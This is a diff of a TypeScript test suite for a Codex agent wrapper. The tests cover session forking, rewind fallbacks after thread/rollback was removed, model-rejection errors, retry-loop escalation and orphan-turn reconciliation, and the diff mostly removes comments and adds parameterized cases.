   it('starts shared-subscription forks with their own proxy scope and retires it', async () => {
     MockCodexTransport.userAgent = 'mock-codex/0.153.4';
     const home = await fs.mkdtemp(path.join(os.tmpdir(), 'codex-guest-fork-'));
@@ -25043,8 +26253,6 @@ describe('CodexAgent.forkSdkSession', () => {
         deviceHostedGuestProviderId: 'openai',
         deviceHostedGuestModelIds: ['gpt-5.4'],
       }));
-      // The guest session is this one-shot fork host's own key (never registered as a guest
-      // session; codexProxyGuestRoute.test.ts covers that the guard then refuses everything).
       const spawnCtx = prepare.mock.calls[0]?.[1];
       expect(spawnCtx?.deviceHostedGuestSessionId).toMatch(/^local-fork:[0-9a-f-]{36}$/);
       expect(spawnCtx?.accountHostKey?.startsWith(`${spawnCtx.deviceHostedGuestSessionId}:`)).toBe(true);
@@ -25053,7 +26261,6 @@ describe('CodexAgent.forkSdkSession', () => {
       expect(onHostRetired).toHaveBeenCalledOnce();
     } finally { await agent.dispose(); }
   });
-  // Shared-provider forks must never discover history in the owner's default home.
   it('forks shared-provider history in the host-resolved guest home', async () => {
     const resolveCodexThreadStorage = vi.fn();
     const prepareCodexResumeSession = vi.fn();
@@ -25074,8 +26281,6 @@ describe('CodexAgent.forkSdkSession', () => {
     expect(resolveCodexThreadStorage).not.toHaveBeenCalled();
     expect(prepareCodexResumeSession).not.toHaveBeenCalled();
   });
-  // Fail closed: without the shared provider a guest fork would start an ordinary host that
-  // can use the owner's own login.
   it('refuses a guest fork that has no shared provider before starting any host', async () => {
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, undefined, { userAgent: 'mock-codex/0.153.4' });
@@ -25222,8 +26427,6 @@ describe('CodexAgent.forkSdkSession', () => {
       const host = installFakeHost(agent, undefined, { userAgent: 'mock-codex/0.156.0' });
       const retire = vi.spyOn(agent as any, 'retireHostKey').mockResolvedValue(undefined);
 
-      // 剥离加密 reasoning 的跨供应商 fork 没有原生锚点,以前靠 thread/rollback 裁尾;
-      // 0.156 起该方法已移除,必须在发请求前给出可定位错误,并照常清理已创建子线程。
       await expect(agent.forkSdkSession({
         sourceSdkSessionId: 'source-thread-id',
         upToMessageId: undefined,
@@ -25411,7 +26614,6 @@ describe('CodexAgent.forkSdkSession', () => {
     try {
       await retiring.promise;
       expect(host.unsubscribeThread).toHaveBeenCalledWith(childId);
-      // Codex 0.153 acknowledges unsubscribe but retains the live writer.
       expect(writerActive).toBe(true);
       expect(forkPublished).toBe(false);
       expect(host.request.mock.calls.some(([method]) => method === Method.ThreadResume)).toBe(false);
@@ -25815,6 +27017,7 @@ describe('CodexAgent rewind', () => {
     expect(host.subscribeThread).toHaveBeenLastCalledWith(
       'rollback-thread-id',
       expect.any(Object),
+      expect.any(Object),
     );
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'session_id',
@@ -25824,8 +27027,6 @@ describe('CodexAgent rewind', () => {
     await handle.close();
   });
 
-  // #4421: 0.153+ 的分页线程拒绝 thread/rollback(-32600)。原地回退要改走与
-  // forkSdkSession 相同的原生边界 fork,并把活动线程切到 fork 结果。
   it('falls back to a native turn fork when the paginated thread rejects thread/rollback', async () => {
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, (method) => {
@@ -25865,7 +27066,7 @@ describe('CodexAgent rewind', () => {
     }), expect.objectContaining({ timeoutMs: 60_000 }));
     expect(commitResult).toEqual({ sdkSessionId: 'fork-thread-id' });
     expect(host.subscribeThread).toHaveBeenCalledTimes(2);
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object), expect.any(Object));
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'session_id',
       data: 'fork-thread-id',
@@ -25912,7 +27113,6 @@ describe('CodexAgent rewind', () => {
     await expect(commitRewindFiles('', '', { tailTurnsToDrop: 1 }))
       .rejects.toThrow(/unambiguous native anchor or event timestamp/);
     expect(host.request).not.toHaveBeenCalledWith(Method.ThreadFork, expect.anything());
-    // 活动线程未被替换,后续仍订阅原线程。
     expect(host.subscribeThread).toHaveBeenCalledTimes(1);
     await handle.close();
   });
@@ -25937,8 +27137,6 @@ describe('CodexAgent rewind', () => {
     await handle.close();
   });
 
-  // #4994: Codex 0.156.0 移除了 thread/rollback(openai/codex#44915)。编辑重发 /
-  // 「回到此处」不能再白发一次注定 -32600 的请求,要按 userAgent 直接走原生边界 fork。
   const ROLLBACK_REMOVED_ERROR_TEXT =
     'codex app-server thread/rollback error -32600: Invalid request: unknown variant `thread/rollback`, expected one of `initialize`, `thread/start`, `thread/fork`, `thread/revert`, `thread/turns/list`';
 
@@ -25974,7 +27172,7 @@ describe('CodexAgent rewind', () => {
       cwd: '/repo',
     }), expect.objectContaining({ timeoutMs: 60_000 }));
     expect(commitResult).toEqual({ sdkSessionId: 'fork-thread-id' });
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object), expect.any(Object));
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'session_id',
       data: 'fork-thread-id',
@@ -25985,8 +27183,6 @@ describe('CodexAgent rewind', () => {
 
   it('forks when a daemon of unknown version rejects thread/rollback as an unknown method (#4994)', async () => {
     const agent = new CodexAgent(createDeps());
-    // 远端 / 版本串不可解析的 daemon 仍先试 rollback;真实 0.156 拒绝文本必须被识别为
-    // 「不可用」而不是裸抛。
     const host = installFakeHost(agent, (method) => {
       if (method === Method.ThreadRollback) {
         throw Object.assign(new Error(ROLLBACK_REMOVED_ERROR_TEXT), { code: -32600 });
@@ -26009,14 +27205,12 @@ describe('CodexAgent rewind', () => {
     expect(host.request).toHaveBeenCalledWith(Method.ThreadFork, expect.objectContaining({
       threadId: 'start-thread-id', lastTurnId: 'persisted-boundary',
     }), expect.objectContaining({ timeoutMs: 60_000 }));
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('fork-thread-id', expect.any(Object), expect.any(Object));
     await handle.close();
   });
 
   it('forks with a persisted anchor when a daemon without a parseable version rejects thread/rollback as removed (#5002 P1)', async () => {
     const agent = new CodexAgent(createDeps());
-    // userAgent 无版本串:版本门控无法判断 fork 能力,但 unknown variant 拒绝已证明
-    // daemon ≥ 0.156.0,有持久化锚点时必须走 fork 而不是报 rewind unavailable。
     const host = installFakeHost(agent, (method) => {
       if (method === Method.ThreadRollback) {
         throw Object.assign(new Error(ROLLBACK_REMOVED_ERROR_TEXT), { code: -32600 });
@@ -26074,8 +27268,6 @@ describe('CodexAgent rewind', () => {
     expect(isCodexRollbackUnavailableError(new Error('unknown variant `thread/fork`'))).toBe(false);
   });
 
-  // #4994 follow-up:首条消息(或 /clear、重建、切换后的第一轮)之前没有 turn 可作 fork 边界。
-  // 宿主确认是线程第一轮时换一条按当前配置新开的空线程,而不是报「无可用边界」。
   const freshThreadStartImpl = () => {
     let threadStarts = 0;
     return (method: string) => {
@@ -26112,14 +27304,12 @@ describe('CodexAgent rewind', () => {
     expect(methods).not.toContain(Method.ThreadFork);
     expect(methods).not.toContain(Method.ThreadTurnsList);
     expect(methods.filter((method) => method === Method.ThreadStart)).toHaveLength(2);
-    // 生命周期替换的内层请求带晚到响应窗口(10s 接受期限 + 5min，见
-    // PROFILE_LIFECYCLE_LATE_RESPONSE_GRACE_MS)，不是无选项的裸调用。
     expect(host.request).toHaveBeenLastCalledWith(
       Method.ThreadStart,
       expect.objectContaining({ cwd: '/repo' }),
       expect.objectContaining({ timeoutMs: 310_000 }),
     );
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('fresh-thread-id', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('fresh-thread-id', expect.any(Object), expect.any(Object));
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'session_id',
       data: 'fresh-thread-id',
@@ -26128,8 +27318,6 @@ describe('CodexAgent rewind', () => {
     await handle.close();
   });
 
-  // Rewind forks must discover tools under the same task identity as fresh
-  // threads; the original test covered only first-turn replacement.
   it.each([false, true])('holds MCP discovery identity during rewind (native fork: %s)', async (nativeFork) => {
     const order: string[] = [];
     const deps = createDeps();
@@ -26235,7 +27423,7 @@ describe('CodexAgent rewind', () => {
       .resolves.toEqual({ sdkSessionId: 'fresh-thread-id' });
     expect(host.request).toHaveBeenCalledWith(Method.ThreadRollback, { threadId: 'start-thread-id', numTurns: 2 });
     expect(host.request).not.toHaveBeenCalledWith(Method.ThreadFork, expect.anything());
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('fresh-thread-id', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('fresh-thread-id', expect.any(Object), expect.any(Object));
     await handle.close();
   });
 
@@ -26353,7 +27541,7 @@ describe('CodexAgent rewind', () => {
     expect(retireHostKey).toHaveBeenCalledWith(
       'local',
       'thread/rollback subscription release',
-      expect.objectContaining({ failIfActive: false }),
+      expect.objectContaining({ failIfActive: true }),
     );
     expect(host.subscribeThread).toHaveBeenCalledTimes(1);
     await expect(
@@ -26654,7 +27842,11 @@ describe('CodexAgent turn lifecycle', () => {
     await handle.close();
   });
 
-  it('interrupts a retrying turn when Codex reports that its model is unavailable', async () => {
+  it.each([
+    { additionalDetails: "unexpected status 400 Bad Request: The 'gpt-6.1-sol' model is not supported when using Codex with a ChatGPT account.", status: 400 },
+    { additionalDetails: 'unexpected status 403 Forbidden: user not allowed to access model. This user can only access models=[qwen/synthetic]. Tried to access group/synthetic-model', status: 403 },
+    { additionalDetails: 'HTTP 407: ' + JSON.stringify({ error: { code: '407', message: 'NovaException - ' + JSON.stringify({ error: { code: 'ACCOUNT_SHARING_ACCESS_DENIED', message: 'Apply: https://example.invalid/apply' } }) } }), status: 407 },
+  ])('interrupts a retrying turn on explicit model rejection ($status)', async ({ additionalDetails, status }) => {
     const interruptAck = deferred<Record<string, never>>();
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, method => method === Method.TurnInterrupt ? interruptAck.promise : undefined);
@@ -26669,8 +27861,8 @@ describe('CodexAgent turn lifecycle', () => {
       const turnId = 'turn-1';
       const error = {
         message: 'Reconnecting... 1/5',
-        additionalDetails: "unexpected status 400 Bad Request: The 'gpt-6.1-sol' model is not supported when using Codex with a ChatGPT account.",
-        codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: 400 } },
+        additionalDetails,
+        codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: status } },
       } as const;
 
       handlers.turnStarted?.({ threadId, turn: { id: turnId } });
@@ -26687,8 +27879,8 @@ describe('CodexAgent turn lifecycle', () => {
       expect(await nextEvent(iterator)).toMatchObject({
         type: 'error',
         data: {
-          message: expect.stringContaining('[MODEL_SELECTION_UNAVAILABLE]'),
-          reason: 'model_unavailable', isTerminal: true, willRetry: false,
+          message: expect.stringContaining(status === 407 ? 'https://example.invalid/apply' : '[MODEL_SELECTION_UNAVAILABLE]'),
+          reason: status === 407 ? 'account_access_denied' : 'model_unavailable', isTerminal: true, willRetry: false,
         },
       });
       expect(await nextEvent(iterator)).toMatchObject({ type: 'status', data: { isRunning: false } });
@@ -26701,7 +27893,46 @@ describe('CodexAgent turn lifecycle', () => {
     }
   });
 
-  it.each([true, false])('marks partial sampling output failed on model rejection with willRetry=%s', async (willRetry) => {
+  it.each([
+    ['retry', 'old', 'http', 'codex_compaction_model_unavailable'],
+    ['terminal', 'old', 'http', 'codex_compaction_model_unavailable'],
+    ['completed', 'old', 'http', 'codex_compaction_model_unavailable'],
+    ['retry', 'selected', 'http', 'model_unavailable'],
+    ['retry', 'old', 'bridge', 'codex_compaction_model_unavailable'],
+    ['terminal', 'old', 'bridge', 'codex_compaction_model_unavailable'],
+    ['completed', 'old', 'bridge', 'codex_compaction_model_unavailable'],
+  ] as const)('attributes a %s denial of %s via %s to the correct model', async (notification, rejected, transport, reason) => {
+    const agent = new CodexAgent(createDeps({}, {
+      getRejectedCodexDownshiftModel: (session, thread, turn) =>
+        session === 'downshift' && thread === 'start-thread-id' && turn === 'turn-1' ? { model: rejected, transport } : undefined,
+    }));
+    const host = installFakeHost(agent, method => method === Method.TurnInterrupt ? {} : undefined);
+    const handle = await agent.startSession({ sessionId: 'downshift', model: 'selected', workingDir: '/repo' });
+    try {
+      const handlers = host.getThreadHandlers()!;
+      const iterator = handle.events()[Symbol.asyncIterator]();
+      const threadId = 'start-thread-id';
+      const turnId = 'turn-1';
+      const error = { message: transport === 'bridge'
+        ? 'Native provider request failed [phase=adapter-event; HTTP 403; category=permission; request=fixture]'
+        : 'unexpected status 403: {"error":{"code":"user_model_access_denied"}}' };
+      handlers.turnStarted?.({ threadId, turn: { id: turnId } });
+      if (notification === 'completed') {
+        handlers.turnCompleted?.({ threadId, turn: { id: turnId, status: 'failed', error } });
+      } else {
+        handlers.error?.({ threadId, turnId, willRetry: notification === 'retry', error });
+      }
+      expect(await nextEvent(iterator)).toMatchObject({ type: 'error', data: { reason, isTerminal: true } });
+      expect(host.request.mock.calls.filter(([method]) => method === Method.TurnInterrupt)).toHaveLength(notification === 'retry' ? 1 : 0);
+    } finally {
+      await handle.close();
+    }
+  });
+
+  it.each([true, false].flatMap(willRetry => [
+    { willRetry, code: 'model_not_found', status: 400 },
+    { willRetry, code: 'user_model_access_denied', status: 403 },
+  ]))('marks partial sampling output failed on model rejection ($status, retry=$willRetry)', async ({ willRetry, code, status }) => {
     const interruptAck = deferred<Record<string, never>>();
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, method => method === Method.TurnInterrupt ? interruptAck.promise : undefined);
@@ -26715,8 +27946,8 @@ describe('CodexAgent turn lifecycle', () => {
       const turnId = 'turn-1';
       const error = {
         message: 'Reconnecting... 1/5',
-        codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: 400 } },
-        additionalDetails: '{"error":{"code":"model_not_found"}}',
+        codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: status } },
+        additionalDetails: JSON.stringify({ error: { code } }),
       };
 
       handlers.turnStarted?.({ threadId, turn: { id: turnId } });
@@ -26745,6 +27976,37 @@ describe('CodexAgent turn lifecycle', () => {
       await expect(nextEvent(iterator)).rejects.toThrow('timed out waiting for event');
     } finally {
       await handle.close();
+    }
+  });
+
+  it.each(['success', 'cancel'] as const)('keeps %s authoritative while a denied-model interrupt is pending', async ending => {
+    const interruptAck = deferred<Record<string, never>>();
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, method => method === Method.TurnInterrupt ? interruptAck.promise
+      : method === Method.TurnStart ? { turn: { id: 'turn-1' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'denial-settlement', model: 'gpt-6.1-sol', workingDir: '/repo' });
+    const cancellation = new AbortController();
+    const events: AgentEvent[] = [];
+    const pump = (async () => { for await (const event of handle.events()) events.push(event); })();
+    try {
+      await handle.send({ type: 'user', content: 'hello' }, { signal: cancellation.signal });
+      const handlers = host.getThreadHandlers()!;
+      const threadId = 'start-thread-id', turnId = 'turn-1';
+      handlers.turnStarted?.({ threadId, turn: { id: turnId } });
+      handlers.error?.({ threadId, turnId, willRetry: true, error: {
+        message: 'Reconnecting... 1/5', additionalDetails: 'HTTP 403: user not allowed to access model',
+        codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: 403 } },
+      } });
+      expect(handle.isTurnRunning?.()).toBe(true);
+      if (ending === 'success') handlers.turnCompleted?.({ threadId, turn: { id: turnId, status: 'completed' } });
+      else cancellation.abort();
+      interruptAck.resolve({});
+      await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
+      expect(events.some(e => e.type === 'error' && (e.data as { reason?: string }).reason === 'model_unavailable')).toBe(false);
+      if (ending === 'success') expect(events.filter(e => e.type === 'done')).toHaveLength(1);
+    } finally {
+      await handle.close();
+      await pump;
     }
   });
 
@@ -26783,9 +28045,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('escalates a persistent willRetry retry-loop to a terminal error (issue #677)', async () => {
-    // 远端摸不到 Codex 后端时 daemon 无限发 willRetry=true — 升级逻辑应在阈值处
-    // 合成终态错误并复位 turn (isTurnRunning=false + Done status), 消息里带原始
-    // 末次错误与 SSH 代理隧道提示 (session 带 remoteHostId)。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent);
     const handle = await agent.startSession({
@@ -26811,7 +28070,6 @@ describe('CodexAgent turn lifecycle', () => {
       willRetry: true,
       error: { message: 'unexpected status 403 Forbidden, url: https://chatgpt.com/backend-api/codex/responses' },
     } as const;
-    // 第 1 次 silent, 第 2 次透一条非终止提示, 之后静默直到升级阈值 (30 次)。
     handlers.error?.(willRetryError);
     handlers.error?.(willRetryError);
     const notice = await nextEvent(iterator);
@@ -26824,7 +28082,6 @@ describe('CodexAgent turn lifecycle', () => {
     for (let i = 0; i < 28; i += 1) {
       handlers.error?.(willRetryError);
     }
-    // 第 30 次触发升级: 终态 error + Done status, turn 复位。
     const terminalError = await nextEvent(iterator);
     expect(terminalError.type).toBe('error');
     const terminalData = terminalError.data as { message: string; isTerminal: boolean };
@@ -26840,8 +28097,6 @@ describe('CodexAgent turn lifecycle', () => {
     });
     expect(handle.isTurnRunning?.()).toBe(false);
 
-    // 升级时补 turn/interrupt (review: PR #715 五轮审核 P1) — daemon 侧原 turn
-    // 不得继续空转烧远端资源 / 撞下一轮 send 的新 turn。
     await vi.waitFor(() => {
       expect(host.request).toHaveBeenCalledWith(
         Method.TurnInterrupt,
@@ -26849,7 +28104,6 @@ describe('CodexAgent turn lifecycle', () => {
       );
     });
 
-    // 升级后晚到的 turnCompleted 不得重复发终态事件 (墓碑路径)。
     handlers.turnCompleted?.({
       threadId: 'start-thread-id',
       turn: { id: 'turn-1', status: 'failed', error: { message: 'x' } },
@@ -26859,9 +28113,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('does NOT escalate an invalid-credential retry-loop either (auth-related, review P1)', async () => {
-    // invalid_api_key / authentication_error 这类「凭证无效」错误没有 401 字面,
-    // 但 translator 同样按 auth UX 分类 — 升级判定必须排除同一集合, 否则会被
-    // 误升级成「后端不可达」(提示用户去查网络/代理, 方向全错)。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent);
     const handle = await agent.startSession({
@@ -26886,7 +28137,6 @@ describe('CodexAgent turn lifecycle', () => {
     for (let i = 0; i < 35; i += 1) {
       handlers.error?.(invalidKeyError);
     }
-    // auth UX 透出 (isTerminal:false), 但不升级终态、不发 interrupt。
     const first = await nextEvent(iterator);
     expect(first).toMatchObject({
       type: 'error',
@@ -26924,7 +28174,6 @@ describe('CodexAgent turn lifecycle', () => {
       willRetry: true,
       error: { message: 'unexpected status 401 Unauthorized: Missing bearer' },
     } as const;
-    // auth retry-loop: 第一条透出 (等待式 sync UX), 其余 dedupe; 超阈值也不升级。
     for (let i = 0; i < 35; i += 1) {
       handlers.error?.(authError);
     }
@@ -26939,8 +28188,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('ignores an orphan turnStarted after a failed turn/start and interrupts it server-side (greptile P1)', async () => {
-    // turn/start RPC 失败 (超时/拒绝) 不代表 server 没建 turn — daemon 实际
-    // 建了的 turn 迟到的 started 不得重新激活已报终态错误的会话。
     let failTurnStart = true;
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, (method) => {
@@ -26962,7 +28209,6 @@ describe('CodexAgent turn lifecycle', () => {
     const iterator = handle.events()[Symbol.asyncIterator]();
 
     await handle.send({ type: 'user', content: 'hello' });
-    // send 开头先推 status isRunning:true, 然后才是 turn/start 失败的终态序列。
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'status',
       data: { isRunning: true },
@@ -26976,7 +28222,6 @@ describe('CodexAgent turn lifecycle', () => {
       data: { status: 'Done', isRunning: false },
     });
 
-    // daemon 实际建了 turn → 迟到 started: 立墓碑 + 补 interrupt, 不重新激活。
     handlers.turnStarted?.({
       threadId: 'start-thread-id',
       turn: { id: 'orphan-turn-id' },
@@ -26989,11 +28234,8 @@ describe('CodexAgent turn lifecycle', () => {
         expect.objectContaining({ turnId: 'orphan-turn-id' }),
       );
     });
-    // 孤儿事件不再产生任何 UI 事件。
     await expect(nextEvent(iterator)).rejects.toThrow('timed out waiting for event');
 
-    // 守卫不挡后续正常发送: 下一次 turn/start 成功后 turn 正常激活
-    // (handleTurnStartResp 清守卫标记并置 currentTurnId)。
     failTurnStart = false;
     await handle.send({ type: 'user', content: 'again' });
     expect(handle.isTurnRunning?.()).toBe(true);
@@ -27002,10 +28244,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('clears an accepted started-before-resp turn when turn/start later fails (greptile R6 P1)', async () => {
-    // started-before-resp 是协议允许的乱序: turnStarted 先于响应到达并被接受
-    // (currentTurnId/isTurnInFlight 置位) — 随后 turn/start RPC 失败时, 失败收口
-    // 必须把这个活跃 turn 一起收掉, 否则 UI 已 Done 但 isTurnRunning() 永真,
-    // 下一条 send 被 in-flight guard 挡死。
     const turnStart = deferred<unknown>();
     let failTurnStart = true;
     const agent = new CodexAgent(createDeps());
@@ -27032,12 +28270,10 @@ describe('CodexAgent turn lifecycle', () => {
     }
     expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(1);
 
-    // started-before-resp: turnStarted 先于响应到达并被接受, turn 状态置位。
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'early-turn' } });
     expect(handle.isTurnRunning?.()).toBe(true);
     expect(handle.getCurrentTurnId?.()).toBe('early-turn');
 
-    // turn/start 随后失败 → 失败收口把活跃 turn 一起收掉: 清状态 + 补 interrupt。
     turnStart.reject(new Error('codex app-server turn/start timed out after 60000ms'));
     await sendPromise;
 
@@ -27056,11 +28292,9 @@ describe('CodexAgent turn lifecycle', () => {
       );
     });
 
-    // 该 turn 已立墓碑: 迟到的 turnCompleted 被挡, 不产生 UI 事件。
     handlers.turnCompleted?.({ threadId: 'start-thread-id', turn: { id: 'early-turn', status: 'completed' } });
     await expect(nextEvent(iterator)).rejects.toThrow('timed out waiting for event');
 
-    // 下一条 send 不被 in-flight guard 挡死, turn 正常激活。
     failTurnStart = false;
     await handle.send({ type: 'user', content: 'again' });
     expect(handle.isTurnRunning?.()).toBe(true);
@@ -27069,10 +28303,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('buffers an ambiguous turnStarted during a retry-pending window and interrupts it once the response proves it an orphan (codex R9 P2)', async () => {
-    // 第一次 turn/start 失败立孤儿守卫; 第二次 send 的 turn/start 在飞期间
-    // 第一次的迟到 started 到达 — 归属不明 (协议不带 request id), 必须缓冲
-    // 隔离而不是接受 (否则孤儿 item 事件渲染到第二次 send 下)。响应到了按
-    // turnId 对账: 不一致 → interrupt + 墓碑; 响应的 turn 正常激活。
     const firstStart = deferred<unknown>();
     const secondStart = deferred<unknown>();
     let attempt = 0;
@@ -27094,7 +28324,6 @@ describe('CodexAgent turn lifecycle', () => {
     const handlers = subscribeCalls[0]?.[1];
     const iterator = handle.events()[Symbol.asyncIterator]();
 
-    // 第一次 send → turn/start 悬挂 → 失败 (立孤儿守卫)。
     const send1 = handle.send({ type: 'user', content: 'first' });
     for (let i = 0; i < 5; i += 1) {
       if (host.request.mock.calls.some(([method]) => method === Method.TurnStart)) break;
@@ -27109,14 +28338,11 @@ describe('CodexAgent turn lifecycle', () => {
       data: { status: 'Done', isRunning: false },
     });
 
-    // 第二次 send → turn/start 在飞 → 第一次的迟到 started 到达: 缓冲隔离,
-    // 既不激活也不立即 interrupt (归属未定)。
     const send2 = handle.send({ type: 'user', content: 'second' });
     for (let i = 0; i < 5; i += 1) {
       if (host.request.mock.calls.filter(([method]) => method === Method.TurnStart).length >= 2) break;
       await Promise.resolve();
     }
-    // send2 开头的 turn-start status 先消费掉, 后续事件流才只反映通知路径。
     expect(await nextEvent(iterator)).toMatchObject({ type: 'status', data: { isRunning: true } });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'orphan-turn' } });
     expect(handle.isTurnRunning?.()).toBe(false);
@@ -27128,8 +28354,6 @@ describe('CodexAgent turn lifecycle', () => {
       ),
     ).toBe(false);
 
-    // 缓冲期间孤儿 turn 的 item/error 事件不得穿透到本次 send 的事件流
-    // (greptile R10 P1): stale guard 把 buffered id 一并隔离。
     handlers.itemStarted?.({
       threadId: 'start-thread-id',
       turnId: 'orphan-turn',
@@ -27137,7 +28361,6 @@ describe('CodexAgent turn lifecycle', () => {
     });
     await expect(nextEvent(iterator)).rejects.toThrow('timed out waiting for event');
 
-    // 第二次响应 turn-2 ≠ orphan-turn → 孤儿坐实: interrupt + 墓碑; turn-2 激活。
     secondStart.resolve({ turn: { id: 'turn-2' } });
     await send2;
     await vi.waitFor(() => {
@@ -27152,9 +28375,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('activates a buffered turnStarted when the turn/start response returns the same id (codex R9 P2)', async () => {
-    // 同款 pending 窗口, 但到达的 started 就是在飞 RPC 自己的 (合法
-    // started-before-resp 与孤儿守卫共存): 缓冲期间不激活; 响应 id 一致 →
-    // 正常激活, 不发 interrupt。
     const firstStart = deferred<unknown>();
     const secondStart = deferred<unknown>();
     let attempt = 0;
@@ -27188,12 +28408,10 @@ describe('CodexAgent turn lifecycle', () => {
       if (host.request.mock.calls.filter(([method]) => method === Method.TurnStart).length >= 2) break;
       await Promise.resolve();
     }
-    // 在飞 RPC 自己的 started 先到: 缓冲, 不立即激活。
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'early-turn' } });
     expect(handle.isTurnRunning?.()).toBe(false);
     expect(handle.getCurrentTurnId?.()).toBeNull();
 
-    // 响应 id 一致 → 激活, 全程无 interrupt。
     secondStart.resolve({ turn: { id: 'early-turn' } });
     await send2;
     expect(handle.isTurnRunning?.()).toBe(true);
@@ -27205,9 +28423,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('replays a buffered terminal error on reconcile so the send settles instead of hanging (greptile R11 P1)', async () => {
-    // 合法 turn 的 started 先于响应到达并进缓冲, 缓冲期间 daemon 直接发了
-    // terminal error: 直接丢弃会把尸体 turn 激活成 in-flight, send 永久卡
-    // generating — 终态必须缓存, 对账确认合法后重放收口。
     const firstStart = deferred<unknown>();
     const secondStart = deferred<unknown>();
     let attempt = 0;
@@ -27229,7 +28444,6 @@ describe('CodexAgent turn lifecycle', () => {
     const handlers = subscribeCalls[0]?.[1];
     const iterator = handle.events()[Symbol.asyncIterator]();
 
-    // 第一次 send 失败立孤儿守卫。
     const send1 = handle.send({ type: 'user', content: 'first' });
     for (let i = 0; i < 5; i += 1) {
       if (host.request.mock.calls.some(([method]) => method === Method.TurnStart)) break;
@@ -27244,7 +28458,6 @@ describe('CodexAgent turn lifecycle', () => {
       data: { status: 'Done', isRunning: false },
     });
 
-    // 第二次 send: 自己的 started 先到进缓冲; 缓冲期间 daemon 直接 terminal error。
     const send2 = handle.send({ type: 'user', content: 'second' });
     for (let i = 0; i < 5; i += 1) {
       if (host.request.mock.calls.filter(([method]) => method === Method.TurnStart).length >= 2) break;
@@ -27259,11 +28472,8 @@ describe('CodexAgent turn lifecycle', () => {
       willRetry: false,
       error: { message: 'instant backend failure' },
     });
-    // 缓冲期间终态不出事件 (缓存等响应)。
     expect(handle.isTurnRunning?.()).toBe(false);
 
-    // 响应 id 一致 → 合法: 重放 terminal error → send 收口 (error + Done),
-    // 尸体 turn 不被激活, 也不吃 interrupt。
     secondStart.resolve({ turn: { id: 'turn-2' } });
     await send2;
     expect(await nextEvent(iterator)).toMatchObject({
@@ -27281,9 +28491,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('replays a buffered turnCompleted on reconcile so the send settles instead of hanging (greptile R11 P1)', async () => {
-    // 合法 turn 缓冲期间 daemon 直接完成 (极快 turn / started-before-resp 后
-    // 立即 completed): completed 缓存, 对账一致后重放 — send 收 Done+done
-    // 收口, 尸体 turn 不被激活 (重放自动记墓碑挡住激活路径)。
     const firstStart = deferred<unknown>();
     const secondStart = deferred<unknown>();
     let attempt = 0;
@@ -27331,7 +28538,6 @@ describe('CodexAgent turn lifecycle', () => {
 
     secondStart.resolve({ turn: { id: 'turn-2' } });
     await send2;
-    // 重放 completed → status Done + done 事件收口; 尸体 turn 不激活。
     expect(await nextEvent(iterator)).toMatchObject({
       type: 'status',
       data: { status: 'Done', isRunning: false },
@@ -27343,9 +28549,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('discards buffered terminal events once the response proves the turn an orphan (greptile R11 P1)', async () => {
-    // 缓冲期间孤儿 turn 的 terminal error + completed 都进缓存; 响应 id 不同
-    // → 缓存丢弃 + 墓碑 + interrupt; send2 不被孤儿终态收口, 响应的 turn
-    // 正常激活 (R10 隔离语义不被重放机制破坏)。
     const firstStart = deferred<unknown>();
     const secondStart = deferred<unknown>();
     let attempt = 0;
@@ -27396,11 +28599,8 @@ describe('CodexAgent turn lifecycle', () => {
       error: { message: 'orphan failure' },
     });
     handlers.turnCompleted?.({ threadId: 'start-thread-id', turn: { id: 'orphan-turn', status: 'failed' } });
-    // 孤儿终态全在缓存里, 事件流无输出。
     await expect(nextEvent(iterator)).rejects.toThrow('timed out waiting for event');
 
-    // 响应 turn-2 ≠ orphan-turn → 孤儿终态随缓存一并丢弃: 墓碑 + interrupt,
-    // turn-2 正常激活, send2 不被提前收口。
     secondStart.resolve({ turn: { id: 'turn-2' } });
     await send2;
     await vi.waitFor(() => {
@@ -27415,9 +28615,6 @@ describe('CodexAgent turn lifecycle', () => {
   });
 
   it('replays early item events of a valid buffered turn after the response accepts it (codex R12 P1)', async () => {
